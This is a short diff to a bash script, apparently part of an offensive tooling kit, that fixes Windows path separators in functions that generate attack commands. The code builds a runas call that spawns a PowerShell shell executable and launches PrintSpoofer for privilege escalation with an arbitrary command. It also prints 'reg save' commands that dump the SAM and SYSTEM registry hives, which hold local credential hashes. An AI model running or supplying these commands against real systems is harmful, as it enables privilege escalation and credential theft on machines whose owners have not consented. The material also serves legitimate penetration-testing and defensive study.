@@ -390,7 +390,7 @@ perform_runas() {
     if [[ -z $cmd ]]; then
         cmd=$(get_powershell_interactive_shell)
         output_cmd+=$(create_run_windows_exe)
-        cmd="$temp_dir/run_windows.exe"
+        cmd="$temp_dir\\run_windows.exe"
     fi
     if [[ -z "$domain" ]]; then
         domain_option=""
@@ -496,9 +496,9 @@ perform_printspoofer() {
         run_in_background="true"
     fi
     if [[ "$run_in_background" == "true" ]]; then
-        echo "cmd /c \"start /b $temp_dir\printspoofer.exe -c \"\"$cmd\"\"\""
+        echo "cmd /c \"start /b $temp_dir\\printspoofer.exe -c \"\"$cmd\"\"\""
     else
-        echo ".\printspoofer.exe -c \"$cmd\""
+        echo "$temp_dir\\printspoofer.exe -c \"$cmd\""
     fi
 }
 
@@ -782,8 +782,8 @@ perform_remote_regsave() {
 
 perform_local_regsave() {
     set_windows_temp_dir
-    echo "reg save hklm\sam $temp_dir/sam.hive"
-    echo "reg save hklm\system $temp_dir/system.hive"
+    echo "reg save hklm\sam $temp_dir\\sam.hive"
+    echo "reg save hklm\system $temp_dir\\system.hive"
     if [ -z "$target_sam" ]; then
         target_sam=sam.hive
     fi
